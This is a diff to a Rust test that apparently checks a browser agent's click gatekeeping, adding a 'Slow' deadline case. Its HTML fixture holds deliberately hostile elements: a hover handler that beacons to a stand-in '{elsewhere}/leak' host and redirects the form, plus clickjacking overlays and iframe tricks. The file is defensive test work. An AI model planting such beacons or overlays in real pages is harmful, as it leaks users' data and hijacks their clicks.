@@ -443,7 +443,7 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
         r#"<form method="post" action="/saved">Refundable until one week before arrival<input type="number" aria-label="Deadline" aria-valuenow="7"><select aria-label="Policy" name="policy" aria-checked="false"><option value="strict">Strict</option></select><button>Save</button><button formaction="https://elsewhere.example">Redirect</button></form>
         <form method="post" action="/framed"><button onmouseenter="navigator.sendBeacon('{elsewhere}/leak'); this.formAction='https://elsewhere.example'"><iframe srcdoc="<style>*{{margin:0;width:100%;height:100%}}</style><form action='/other'><button></button></form>"></iframe>Framed</button></form>
         <form method="post" action="?refund=none"><button>Query</button></form>
-        <form><button aria-disabled="true">Off</button></form><form><button>Busy</button><button>Stopped</button></form>
+        <form><button aria-disabled="true">Off</button></form><form><button>Busy</button><button>Stopped</button><button>Slow</button></form>
         <div style="position:relative;width:200px;height:50px"><form><button style="width:200px;height:50px">Under</button></form><div style="position:absolute;inset:0">Terms changed</div></div>
         <script>customElements.define('x-terms', class extends HTMLElement {{ static formAssociated = true }})</script>
         <form><x-terms name="refund" role="slider" aria-label="Deadline" aria-valuenow="7">7</x-terms><button>Custom</button></form><form><select name="token"><option value="s3cret">Main</option></select><button>Token</button></form>
@@ -494,9 +494,8 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
 
     let cite = format!("standing:{revision}");
     let caller = host.agent_citing(Some(&cite));
-    // The page's last frame is up, so all before it is there to read.
     host.framed_element(CALLER.into(), id, "Foreign").await;
-    let page = host.look("observe", id, json!({})).await;
+    let page = host.look("observe", id, json!({"all": true})).await;
     for name in [
         "Foreign",
         "Redirect",
@@ -520,6 +519,7 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
         ("Under", "covered_target", "r123456789abf"),
         ("Busy", "session_paused", "r123456789aba"),
         ("Stopped", "gatekeeper_denied", "r123456789ab9"),
+        ("Slow", "deadline", "r123456789ab8"),
         ("Framed", "", "r123456789abe"),
         ("Save", "", "r123456789abc"),
     ] {
@@ -535,12 +535,16 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
         assert!(paused.message.contains("--intent"));
         assert!(paused.details["stop"]["confirmation"]["risk_p"].is_null());
         assert_eq!(judge.judged(), before);
-        let args = json!({"request":request,"plan":{"steps":[]},"confirm":paused.details["stop"]["confirmation"]["id"]});
+        let args = json!({"request":request,"plan":{"steps":[],"within":if name == "Slow" { 1 } else { 60 }},"confirm":paused.details["stop"]["confirmation"]["id"]});
         let other = async {
-            if name == "Stopped" {
+            if ["Stopped", "Slow"].contains(&name) {
                 judge.hold(true);
                 judge.asked_after(before).await;
-                host.owner.says("stop");
+                if name == "Stopped" {
+                    host.owner.says("stop");
+                } else {
+                    tokio::time::sleep(Duration::from_secs(1)).await;
+                }
                 judge.hold(false);
             }
             // Another command has the session until the click is over.
